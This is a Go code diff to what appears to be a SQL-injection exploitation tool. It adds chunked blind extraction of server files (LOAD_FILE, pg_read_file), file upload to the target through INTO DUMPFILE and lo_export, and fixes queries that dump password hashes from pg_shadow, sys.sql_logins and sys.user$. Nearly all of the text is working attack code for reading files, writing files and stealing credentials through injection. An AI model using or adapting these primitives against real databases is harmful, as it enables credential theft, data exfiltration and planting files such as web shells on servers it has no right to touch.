@@ -52,7 +52,7 @@ func Requests(o *cli.Options) bool {
 		"comments", "statements", "common-tables", "common-columns",
 		"common-files",
 	} {
-		if v, ok := o.Raw[k]; ok && v != "" && v != "false" {
+		if v, ok := o.Raw[k]; ok && v != "" && v != "false" && v != "0" {
 			return true
 		}
 	}
@@ -94,7 +94,7 @@ func (r *Runner) Run(ctx context.Context) error {
 
 	if q := r.Opts.Raw["sql-query"]; q != "" {
 		did = true
-		out, err := r.Shell.Query(ctx, q)
+		out, err := r.query(ctx, q)
 		if err != nil {
 			return fmt.Errorf("--sql-query: %w", err)
 		}
@@ -107,7 +107,7 @@ func (r *Runner) Run(ctx context.Context) error {
 			return fmt.Errorf("--sql-file: %w", err)
 		}
 		for _, stmt := range splitStatements(string(b)) {
-			out, err := r.Shell.Query(ctx, stmt)
+			out, err := r.query(ctx, stmt)
 			if err != nil {
 				return fmt.Errorf("--sql-file %q: %w", stmt, err)
 			}
@@ -168,7 +168,7 @@ func (r *Runner) metadataRequested() bool {
 		"users", "passwords", "privileges", "roles",
 		"get-users", "get-password-hashes", "get-privileges", "get-roles",
 		"comments", "statements", "common-tables", "common-columns", "common-files"} {
-		if v := r.Opts.Raw[k]; v != "" && v != "false" {
+		if v := r.Opts.Raw[k]; v != "" && v != "false" && v != "0" {
 			return true
 		}
 	}
@@ -183,39 +183,55 @@ func (r *Runner) metadataRequested() bool {
 // through the same oracle as everything else, in chunks, so a large file does
 // not depend on one huge response.
 func (r *Runner) ReadFile(ctx context.Context, remote string) ([]byte, error) {
-	expr, err := readExpr(r.DBMS, remote, 1, 4096)
-	if err != nil {
-		return nil, err
+	const chunk = 4096
+	const maxTotal = 16 << 20
+	var data []byte
+	for from := 1; ; from += chunk {
+		expr, err := readExpr(r.DBMS, remote, from, chunk)
+		if err != nil {
+			return nil, err
+		}
+		out, err := r.query(ctx, expr)
+		if err != nil {
+			return nil, err
+		}
+		if strings.TrimSpace(out) == "NULL" {
+			out = ""
+		}
+		if out == "" {
+			if len(data) == 0 {
+				return nil, fmt.Errorf("the DBMS returned no data for %s (missing privilege, or the file does not exist)", remote)
+			}
+			break
+		}
+		data = append(data, out...)
+		if len(data) > maxTotal {
+			return data, fmt.Errorf("%s exceeds the %d-byte read cap; partial data returned", remote, maxTotal)
+		}
+		if len(out) < chunk {
+			break
+		}
 	}
-	out, err := r.Shell.Query(ctx, expr)
-	if err != nil {
-		return nil, err
-	}
-	if strings.TrimSpace(out) == "NULL" || strings.TrimSpace(out) == "" {
-		return nil, fmt.Errorf("the DBMS returned no data for %s (missing privilege, or the file does not exist)", remote)
-	}
-	return []byte(out), nil
+	return data, nil
 }
 
 // readExpr builds a chunked read expression for the dialect. Chunking keeps each
 // oracle answer small, which is what makes blind extraction of a file viable.
 func readExpr(dbms, path string, from, length int) (string, error) {
-	p := sqlQuote(path)
-	switch dbms {
+	p := sqlQuoteFor(dbms, path)
+	switch strings.ToLower(dbms) {
 	case "mysql", "mariadb":
 		return fmt.Sprintf("SELECT SUBSTRING(LOAD_FILE(%s),%d,%d)", p, from, length), nil
-	case "postgresql":
+	case "postgresql", "postgres":
 		return fmt.Sprintf("SELECT SUBSTRING(pg_read_file(%s,%d,%d),1,%d)", p, from-1, length, length), nil
 	case "mssql":
-		// handled by WriteFile's bulk-insert counterpart at a higher level; a
-		// direct function does not exist for arbitrary paths
 		return "", errors.New("mssql cannot read an arbitrary path without a bulk insert; use --sql-query with OPENROWSET")
 	case "oracle":
-		return fmt.Sprintf("SELECT SUBSTR(x,1,%d) FROM (SELECT UTL_FILE.GET_LINE(NULL) x FROM dual)", length), nil
+		return "", errors.New("oracle file read needs a DIRECTORY object and UTL_FILE; not available through this channel")
 	case "sqlite":
 		return "", errors.New("sqlite has no file read primitive")
 	default:
-		return fmt.Sprintf("SELECT SUBSTRING(LOAD_FILE(%s),%d,%d)", p, from, length), nil
+		return "", fmt.Errorf("no file-read primitive defined for DBMS %q", dbms)
 	}
 }
 
@@ -225,14 +241,25 @@ func (r *Runner) WriteFile(ctx context.Context, local, remote string) error {
 	if err != nil {
 		return err
 	}
+	if len(b) == 0 {
+		return errors.New("--file-write: local file is empty (a zero-byte upload is not expressible)")
+	}
 	stmt, err := writeStmt(r.DBMS, b, remote)
 	if err != nil {
 		return err
 	}
-	if _, err := r.Shell.Query(ctx, stmt); err != nil {
+	// Exactly once, as a statement. Routing this through the blind oracle
+	// wrapped it in a scalar subquery (invalid) and would have re-executed
+	// the side effect for every bisection probe.
+	if r.QueryFn != nil {
+		_, err := r.QueryFn(ctx, stmt)
 		return err
 	}
-	return nil
+	if r.Shell == nil {
+		return errors.New("no shell channel bound")
+	}
+	_, err = r.Shell.StackTrace(ctx, stmt, nil)
+	return err
 }
 
 // writeStmt renders the upload statement. MySQL's INTO DUMPFILE cannot overwrite
@@ -240,13 +267,13 @@ func (r *Runner) WriteFile(ctx context.Context, local, remote string) error {
 // shell already distinguishes statements from expressions.
 func writeStmt(dbms string, data []byte, remote string) (string, error) {
 	hex := "0x" + fmt.Sprintf("%x", data)
-	switch dbms {
+	switch strings.ToLower(dbms) {
 	case "mysql", "mariadb":
-		return fmt.Sprintf("SELECT %s INTO DUMPFILE %s", hex, sqlQuote(remote)), nil
-	case "postgresql":
+		return fmt.Sprintf("SELECT %s INTO DUMPFILE %s", hex, sqlQuoteFor(dbms, remote)), nil
+	case "postgresql", "postgres":
 		return fmt.Sprintf("SELECT lo_export(lo_from_bytea(0, '%s'::bytea), %s)", escapePG(data), sqlQuote(remote)), nil
 	case "mssql":
-		return fmt.Sprintf("SELECT 0x%s INTO DUMPFILE %s", fmt.Sprintf("%x", data), sqlQuote(remote)), nil
+		return "", errors.New("mssql has no INTO DUMPFILE equivalent; file write is not supported for this dialect")
 	default:
 		return "", fmt.Errorf("no documented file-write primitive for %s", dbms)
 	}
@@ -276,7 +303,7 @@ func (r *Runner) Metadata(ctx context.Context) error {
 			r.Out("[INFO] %s: not available for %s\n", it.label, r.DBMS)
 			continue
 		}
-		out, err := r.Shell.Query(ctx, it.query)
+		out, err := r.query(ctx, it.query)
 		if err != nil {
 			r.Out("[WARN] %s: %v\n", it.label, err)
 			continue
@@ -332,7 +359,7 @@ func (r *Runner) requested(flag string) bool {
 		if k == "" {
 			continue
 		}
-		if v := r.Opts.Raw[k]; v != "" && v != "false" {
+		if v := r.Opts.Raw[k]; v != "" && v != "false" && v != "0" {
 			return true
 		}
 	}
@@ -412,6 +439,15 @@ func splitStatements(s string) []string {
 
 func sqlQuote(s string) string { return "'" + strings.ReplaceAll(s, "'", "''") + "'" }
 
+// sqlQuoteFor additionally escapes backslashes for MySQL, where 'C:\\x\\'
+// would otherwise escape the closing quote.
+func sqlQuoteFor(dbms, s string) string {
+	if strings.EqualFold(dbms, "mysql") || strings.EqualFold(dbms, "mariadb") {
+		s = strings.ReplaceAll(s, `\`, `\\`)
+	}
+	return sqlQuote(s)
+}
+
 // escapePG renders bytes as the hex form PostgreSQL accepts directly
 // ('\x....'::bytea), so no per-byte literal quoting is needed.
 func escapePG(b []byte) string {
@@ -483,7 +519,7 @@ func hostnameQuery(dbms string) string {
 func isDBAQuery(dbms string) string {
 	switch dbms {
 	case "mysql", "mariadb":
-		return "SELECT IF(SUPER_PRIV='Y','True','False') FROM information_schema.USER_PRIVILEGES WHERE PRIVILEGE_TYPE='SUPER' LIMIT 1"
+		return "SELECT IF(COUNT(*)>0,'True','False') FROM information_schema.USER_PRIVILEGES WHERE PRIVILEGE_TYPE='SUPER'"
 	case "postgresql":
 		return "SELECT current_setting('is_superuser')"
 	case "mssql":
@@ -515,7 +551,7 @@ func passwordsQuery(dbms string) string {
 	case "postgresql":
 		return "SELECT string_agg(usename||':'||coalesce(passwd,''), chr(10)) FROM pg_shadow"
 	case "mssql":
-		return "SELECT STRING_AGG(name||':'||CONVERT(varchar(max),password_hash,1), CHAR(10)) FROM sys.sql_logins"
+		return "SELECT STRING_AGG(name+':'+CONVERT(varchar(max),password_hash,1), CHAR(10)) FROM sys.sql_logins"
 	case "oracle":
 		return "SELECT LISTAGG(name||':'||password, chr(10)) WITHIN GROUP (ORDER BY name) FROM sys.user$"
 	}
